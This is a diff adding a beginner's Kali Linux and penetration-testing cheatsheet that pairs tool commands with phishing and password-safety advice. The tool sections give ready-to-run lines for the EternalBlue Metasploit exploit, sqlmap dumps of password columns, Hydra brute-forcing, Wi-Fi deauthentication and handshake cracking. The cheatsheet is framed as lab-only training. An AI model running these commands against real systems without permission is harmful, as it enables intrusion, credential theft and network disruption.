@@ -1,0 +1,222 @@
+DARK WORLD | CYBER SECURITY — Cheatsheet (English)
+LEARN | EXPLORE | SECURE — https://www.darkworld.cv/en/learn
+== LEARNING ROADMAP ==
+1. Set up Kali Linux — Install Kali Linux or boot it from USB, and learn to open the terminal. Watch the channel Boot Tutorial first.
+2. Practice basic commands — Don't memorise — type the commands below in the terminal: create, view and delete files.
+3. Understand files & permissions — Folder structure, chmod / chown and sudo — without these, running tools will be hard.
+4. Learn networking basics — IP addresses, ports, ping — once you understand networks, scanning and testing get easy.
+5. Start with one tool — Begin with Nmap — learn network scanning. Then move to Metasploit and OWASP ZAP.
+6. Practice in your own lab — All practice on your own computer — localhost, your VM or your test site. Never on others’ systems without permission.
+== KALI LINUX BASIC COMMANDS ==
+-- Navigation — where you are, what is here --
+pwd  # Shows which folder you are in
+ls  # Lists files and folders here
+ls -l  # Detailed listing — size, permissions, dates
+ls -la  # Shows everything, including hidden files
+cd Documents  # Go into the Documents folder
+cd ..  # Go one folder up
+clear  # Clears the terminal screen
+-- Create, view & edit files --
+touch note.txt  # Creates an empty file named note.txt
+nano note.txt  # Edit the file inside the terminal (Ctrl+X to exit)
+cat note.txt  # Shows the contents of the file
+mkdir myfolder  # Creates a new folder named myfolder
+cp note.txt copy.txt  # Copies note.txt to copy.txt
+mv note.txt newname.txt  # Renames a file (or moves it)
+rm note.txt  # Deletes the file — careful, no undo
+-- Know your system --
+whoami  # Shows which user you are logged in as
+hostname  # Shows your computer's name
+uname -a  # Shows OS and kernel information
+history  # Lists commands you ran before
+-- Permissions & admin (sudo) --
+sudo apt update  # Updates the package list with admin permission
+chmod +x script.sh  # Makes script.sh executable
+chmod 755 file.txt  # Sets permissions by number (rwxr-xr-x)
+chown rahad file.txt  # Changes file owner to rahad
+-- Install & update software --
+sudo apt update  # Updates the package list with admin permission
+sudo apt upgrade  # Updates installed software
+sudo apt install nmap  # Installs the nmap tool
+-- Searching & help --
+find /home -name "*.txt"  # Finds all .txt files in /home
+grep "error" log.txt  # Finds lines containing "error" in log.txt
+which nmap  # Shows where nmap is installed
+man ls  # Shows the full manual for ls
+echo "Hello World"  # Prints text — very useful in scripts
+-- Network basics --
+ip a  # Shows your IP address and network interfaces
+ping google.com  # Checks your internet connection (Ctrl+C to stop)
+hostname -I  # Shows just your IP address
+ifconfig  # Old-style network interface info
+-- Monitor the system --
+df -h  # Shows free disk space
+free -h  # Shows RAM usage
+ps aux  # Lists currently running programs
+== IMPORTANT TOOLS ==
+[Nmap] Network Scanner
+The most popular tool to discover devices on a network and see which ports are open. Start learning here.
+Install: sudo apt install nmap
+  nmap -sn 192.168.1.0/24  # Shows which devices are on your Wi-Fi network
+  nmap -sV 192.168.1.1  # Shows open ports and service versions on a device
+  nmap -A 192.168.1.1  # Detailed scan with OS detection (takes longer)
+[Metasploit] Exploitation Framework
+A framework for testing vulnerabilities — practice only on your own vulnerable lab VM.
+Install: sudo apt install metasploit-framework
+  msfconsole  # Starts the Metasploit console
+  search smb  # Searches for SMB-related exploits
+  use exploit/windows/smb/ms17_010_eternalblue  # Selects an exploit module
+  show options  # Shows the settings for that exploit
+  set RHOSTS 192.168.1.10  # Sets the target IP (your lab IP)
+  run  # Runs the exploit
+[SQLMap] SQL Injection Testing
+Tests websites for SQL Injection flaws — only on your own test site (localhost). Steps in order: check vulnerability, then database → tables → columns → data.
+Install: sudo apt install sqlmap
+  sqlmap -u "http://localhost/test.php?id=1" --batch  # Step 1: automatic test — checks if the id parameter is injectable
+  sqlmap -u "http://localhost/test.php?id=1" -p id  # Tests only the id parameter
+  sqlmap -u "http://localhost/test.php?id=1" --dbs  # Lists all database names on the test site
+  sqlmap -u "http://localhost/test.php?id=1" --current-db --current-user  # Shows current database and database user
+  sqlmap -u "http://localhost/test.php?id=1" --is-dba  # Checks if the DB user is admin (DBA) — highest risk if yes
+  sqlmap -u "http://localhost/test.php?id=1" -D mydb --tables  # Lists tables inside the mydb database
+  sqlmap -u "http://localhost/test.php?id=1" -D mydb -T users --columns  # Lists columns of the users table (id, username, password…)
+  sqlmap -u "http://localhost/test.php?id=1" -D mydb -T users -C username,password --dump  # Dumps only username and password columns — your test DB only
+  sqlmap -u "http://localhost/login.php" --forms --batch  # Finds and tests login/search forms automatically
+  sqlmap -r request.txt --batch  # Tests using a saved Burp Suite request — good for logged-in pages
+  sqlmap -u "http://localhost/test.php?id=1" --cookie="PHPSESSID=your_session"  # Tests with your login session cookie, so logged-in pages are covered
+  sqlmap -u "http://localhost/test.php?id=1" --level=3 --risk=2  # Deeper, wider testing — slower, own site only
+  sqlmap -u "http://localhost/test.php?id=1" --technique=BEUST  # Chooses techniques: Boolean, Error, Union, Stacked, Time-based
+  sqlmap --wizard  # Beginner mode — asks questions and builds the command for you
+  sqlmap -h  # Shows help for all options
+[Scapy] Packet Crafting & Network Analysis
+A Python network tool — craft, send, sniff and analyse packets by hand. Wireshark only watches packets; Scapy can create them too, which makes it powerful and dangerous: spoofed packets, traffic sniffing and service disruption are all possible. Practice only on your own lab network (your router/VM), never on others’.
+Install: sudo apt install python3-scapy
+  sudo scapy  # Starts the Scapy interactive console (sudo needed to send packets)
+  ls()  # Lists available protocols (IP, TCP, UDP, ICMP…)
+  IP()  # Builds an IP packet — see its structure and defaults
+  IP(dst="192.168.1.1")/ICMP()  # Builds a ping (ICMP) packet to your own router
+  sr1(IP(dst="192.168.1.1")/ICMP())  # Sends the packet and waits for the reply
+  pkt = IP(dst="192.168.1.1")/TCP(dport=80, flags="S")  # Builds a TCP SYN packet — the basis of port scanning
+  pkt.show()  # Shows every field of the built packet
+  sniff(count=10)  # Captures the first 10 packets on your interface
+  sniff(filter="icmp", count=5)  # Captures only ICMP (ping) packets
+  arping("192.168.1.0/24")  # Finds devices on your own Wi-Fi via ARP
+  wrpcap("capture.pcap", packets)  # Saves captured packets to a .pcap file for Wireshark
+  rdpcap("capture.pcap")  # Reads a saved .pcap file for analysis
+[OWASP ZAP] Web Vulnerability Scanner
+Free web vulnerability scanner — learn by scanning your own local site.
+Install: sudo apt install zaproxy
+  zaproxy  # Starts ZAP (graphical interface)
+  Quick Start → Automated Scan  # Run an automated scan with your test site URL
+  Alerts tab  # Vulnerabilities found appear in the Alerts tab
+[Burp Suite] Web Proxy & Testing
+Sits between browser and website to view and modify requests — the core web hacking tool.
+Install: sudo apt install burpsuite
+  burpsuite  # Starts Burp Suite
+  Proxy → Intercept on  # Intercept and view browser requests
+  Target → Site map  # Maps the pages of sites you browse
+[Wireshark] Network Analyzer
+Capture and analyse network traffic — the best way to understand how packets work.
+Install: sudo apt install wireshark
+  sudo wireshark  # Starts Wireshark, pick your interface
+  http  # Filter: show only HTTP packets
+  ip.addr == 192.168.1.1  # Filter packets for one IP address
+[Hydra] Login Testing
+Tests weak login passwords — only on your own lab server and accounts.
+Install: sudo apt install hydra
+  hydra -l admin -P passwords.txt ssh://192.168.1.10  # Tests a password list against your lab SSH server
+  hydra -L users.txt -P passwords.txt ftp://192.168.1.10  # Tests user + password lists against FTP
+[Aircrack-ng] WiFi Security Testing
+The Kali Wi-Fi testing suite — a family of tools: airmon-ng (monitor mode), airodump-ng (view networks, capture packets), aireplay-ng (send packets), aircrack-ng (test your password strength from a captured handshake). Weak passwords can be cracked offline from a handshake — use a strong password with WPA2/WPA3. Test only your own Wi-Fi.
+Install: sudo apt install aircrack-ng
+  iwconfig  # Shows your Wi-Fi card name (wlan0) and status — first step
+  sudo airmon-ng check kill  # Kills processes that block monitor mode
+  sudo airmon-ng start wlan0  # Puts the card into monitor mode (wlan0mon)
+  sudo airodump-ng wlan0mon  # Shows nearby Wi-Fi networks, channels, encryption, signal (Ctrl+C to stop)
+  sudo airodump-ng -c 6 --bssid AA:BB:CC:DD:EE:FF -w mywifi wlan0mon  # Captures only your router (BSSID) packets to a file — use your channel
+  sudo aireplay-ng --deauth 5 -a AA:BB:CC:DD:EE:FF wlan0mon  # Sends deauth to your own router to capture a handshake — own network only
+  aircrack-ng mywifi-01.cap  # Checks whether the capture contains a handshake
+  aircrack-ng -w /usr/share/wordlists/rockyou.txt mywifi-01.cap  # Tests if your password is in the wordlist — if cracked, change it
+  sudo airmon-ng stop wlan0mon  # Stops monitor mode, back to normal
+  sudo systemctl restart NetworkManager  # Restarts Wi-Fi normally
+[John the Ripper] Password Cracking (Offline)
+Offline password-hash strength testing — practice on hashes you create or lab files. Lesson: weak passwords (123456, names, birthdays) crack in seconds; long passphrases are nearly impossible.
+Install: sudo apt install john
+  echo -n "password123" | md5sum  # Creates an MD5 hash of your test password
+  john --format=raw-md5 hash.txt  # Tries to crack hashes in hash.txt (your own hashes)
+  john --wordlist=/usr/share/wordlists/rockyou.txt hash.txt  # Wordlist attack — weak passwords fall here
+  john --show hash.txt  # Shows cracked passwords
+  zip2john myfile.zip > ziphash.txt  # Extracts the hash from your password-protected ZIP
+  john --list=formats | head  # Lists hash formats John supports
+[Gobuster] Directory & DNS Brute Force
+Finds hidden pages/folders (like /admin, /backup) with a wordlist — run only on your own test site (localhost). Lesson: hiding a page name is not security; you need login and permissions.
+Install: sudo apt install gobuster
+  gobuster dir -u http://localhost -w /usr/share/wordlists/dirb/common.txt  # Finds hidden folders/pages on your local site
+  gobuster dir -u http://localhost -w wordlist.txt -x php,txt,html  # Also searches those file extensions
+  gobuster dns -d example.local -w subdomains.txt  # Finds subdomains of your lab domain
+  gobuster dir -u http://localhost -w wordlist.txt -t 50  # Faster scan with 50 threads
+  gobuster dir -u http://localhost -w wordlist.txt -o result.txt  # Saves results to a file
+  gobuster --help  # Shows all modes and options
+[Nikto] Web Server Scanner
+Scans web servers for outdated software, misconfigurations and known flaws — run it on your local server and read the report.
+Install: sudo apt install nikto
+  nikto -h http://localhost  # Scans your local web server
+  nikto -h http://localhost -p 8080  # Scans a specific port (8080)
+  nikto -h http://localhost -o report.html -Format htm  # Saves the report as HTML
+  nikto -h http://localhost -Tuning 123  # Runs only specific test types
+  nikto -Version  # Shows Nikto version — keep tools updated
+[Netcat] Network Swiss Army Knife
+The network “Swiss Army knife” — connect to ports, chat, send files, grab banners. Practice between your own terminals/VMs.
+Install: sudo apt install netcat-traditional
+  nc -lvnp 4444  # Listens on port 4444 — connect from another terminal
+  nc 127.0.0.1 4444  # Connects to port 4444 on your machine, then type messages
+  nc -zv 127.0.0.1 22 80 443  # Checks if those ports are open on your machine
+  nc -l -p 4444 > received.txt  # Saves incoming data to a file — file transfer practice
+  echo "Hello" | nc 127.0.0.1 4444  # Sends a one-line message
+  nc -h  # Shows all options
+[Wifite] WiFi Auditing Automation
+Automates the Aircrack-ng workflow — monitor mode, scanning and handshake capture arranged for you. Use it to audit your own Wi-Fi only, never others’.
+Install: sudo apt install wifite
+  sudo wifite  # Starts Wifite — scans networks, pick your own
+  sudo wifite --kill  # Kills interfering processes first
+  sudo wifite -c 6  # Scans only channel 6 (your router channel)
+  sudo wifite --wpa  # Shows only WPA/WPA2 networks
+  sudo wifite --dict /usr/share/wordlists/rockyou.txt  # Checks if your password is in the wordlist
+  wifite -h  # Shows all options
+[theHarvester] OSINT Information Gathering
+OSINT tool that gathers emails, subdomains and hosts from public sources — check your own domain to see how much of your info is public.
+Install: sudo apt install theharvester
+  theHarvester -d example.com -b duckduckgo  # Public info about a domain from DuckDuckGo (use your own domain)
+  theHarvester -d example.com -b bing -l 100  # Up to 100 results from Bing
+  theHarvester -d example.com -b crtsh  # Finds subdomains from certificate records
+  theHarvester -d example.com -b duckduckgo -f report  # Saves results to a report file
+  theHarvester -h  # Shows all sources and options
+== GUIDES ==
+-- OSINT Basics — Audit Your Own Footprint --
+OSINT means Open Source Intelligence — gathering publicly available information. Attackers collect intel this way before an attack, so learn to audit your own digital footprint.
+* Google your own name: Search your name, phone number and email to see what is public. Hide anything unnecessary in privacy settings.
+* Social media privacy: Public birthdate, school/college and family info make password guessing and phishing easy. Set profile info to Friends-only.
+* Photo metadata: Phone photos can contain GPS location. Turn off location tags before uploading.
+* Check with theHarvester: If you have a domain, run theHarvester to see which emails/subdomains are public.
+* Google dorking idea: Use the site: operator to see indexed pages of your site — remove any backup/config files uploaded by mistake.
+  theHarvester -d your-domain.com -b duckduckgo  # Check public info about your domain
+  whois your-domain.com  # See if domain ownership info is public
+  dig your-domain.com  # See what DNS records reveal
+-- Phishing Guide — The Red Flags --
+Phishing steals passwords or OTPs through fake messages/websites. If you see any of these signals, stop and verify.
+* Urgency and fear: “Your account will be closed”, “click now” — scaring you out of thinking is the phishing trick.
+* Misspelled domains: faceb00k.com instead of facebook.com, bkash-offer.xyz instead of bkash — check the domain letter by letter.
+* Asking for OTP/password: Banks, bKash, Facebook — nobody asks for OTP or password by phone/message. If they do, it is a scammer.
+* Unknown attachments: Don't open ZIP/PDF/EXE files from unknown emails — they may carry malware.
+* Too-good offers: Free money, lottery, free phone — if it sounds too good to be true, it is a trap.
+* How to verify: Don't click the link; open the official app/website yourself. If in doubt, call the official number.
+-- Password Security — Protect Your Accounts --
+Most account hacks happen because of weak or reused passwords. Follow these rules and the risk drops a lot.
+* Long passphrase: Use a 12+ character passphrase, e.g. four random words joined together. Length is strength.
+* Different for every account: One password everywhere means one site leak puts every account in danger.
+* Password manager: Keep passwords in a free manager like Bitwarden — remember just one master password.
+* Turn on 2FA: Enable Two-Factor Authentication (authenticator app) on Gmail, Facebook, bKash and every important account.
+* No personal info: Don't use name, birthdate or phone number — OSINT finds these easily.
+* Check for leaks: Check your email on haveibeenpwned.com. If it appears in a leak, change that password.
+  openssl rand -base64 18  # Generates a strong random password in terminal
+  pwgen -s 16 1  # Generates a 16-character strong password (if pwgen installed)
+Warning: practice only in your own lab (localhost / your VM). Never use on others without permission.
